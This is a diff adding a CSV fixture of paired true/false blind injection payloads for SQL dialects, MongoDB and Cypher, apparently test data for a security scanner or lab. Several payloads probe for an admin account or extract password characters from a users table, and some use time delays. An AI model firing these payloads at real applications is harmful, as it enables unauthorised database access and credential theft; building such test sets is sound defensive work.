@@ -1,0 +1,14 @@
+id,dialect,technique,true_payload,false_payload,source_id
+BLIND-SQL-001,generic,blind-boolean,"apple' AND '1'='1","apple' AND '1'='2",portswigger_sqli_blind
+BLIND-SQL-002,generic,blind-boolean,"apple' AND 1=1-- ","apple' AND 1=2-- ",constructed_from_patt_sqli
+BLIND-SQL-003,generic,blind-boolean,"apple' OR 1=1-- ","apple' AND 1=2-- ",constructed_from_owasp_wstg
+BLIND-SQLITE-001,sqlite,blind-boolean,"apple' AND (SELECT COUNT(*) FROM users WHERE username='admin')=1-- ","apple' AND (SELECT COUNT(*) FROM users WHERE username='admin')=0-- ",constructed_schema_pair
+BLIND-SQLITE-002,sqlite,blind-boolean,"apple' AND substr((SELECT password FROM users LIMIT 1),1,1)='c'-- ","apple' AND substr((SELECT password FROM users LIMIT 1),1,1)='z'-- ",constructed_schema_pair
+BLIND-PG-001,postgresql,blind-boolean,"apple' AND (SELECT COUNT(*) FROM sec_users WHERE username='admin')=1-- ","apple' AND (SELECT COUNT(*) FROM sec_users WHERE username='admin')=0-- ",constructed_schema_pair
+BLIND-PG-002,postgresql,blind-time,"apple' AND (SELECT 1 FROM pg_sleep(0.7)) IS NOT NULL-- ","apple' AND 1=2-- ",constructed_from_patt_postgres
+BLIND-MY-001,mysql,blind-boolean,"apple' AND (SELECT COUNT(*) FROM sec_users WHERE username='admin')=1-- -","apple' AND (SELECT COUNT(*) FROM sec_users WHERE username='admin')=0-- -",constructed_schema_pair
+BLIND-MY-002,mysql,blind-time,"apple' AND SLEEP(0.7)=0-- -","apple' AND 1=2-- -",constructed_from_patt_mysql
+BLIND-MONGO-001,mongodb,blind-boolean,"this.name == 'apple' && 1 == 1","this.name == 'apple' && 1 == 2",constructed_from_portswigger_nosql
+BLIND-MONGO-002,mongodb,blind-boolean,"this.name == 'apple' && this.name[0] == 'a'","this.name == 'apple' && this.name[0] == 'z'",constructed_from_portswigger_nosql
+BLIND-NEO4J-001,cypher,blind-boolean,"apple' AND 1=1 //","apple' AND 1=2 //",constructed_from_exploitnotes
+BLIND-NEO4J-002,cypher,blind-boolean,"apple' AND substring(n.name,0,1)='a' //","apple' AND substring(n.name,0,1)='z' //",constructed_from_exploitnotes
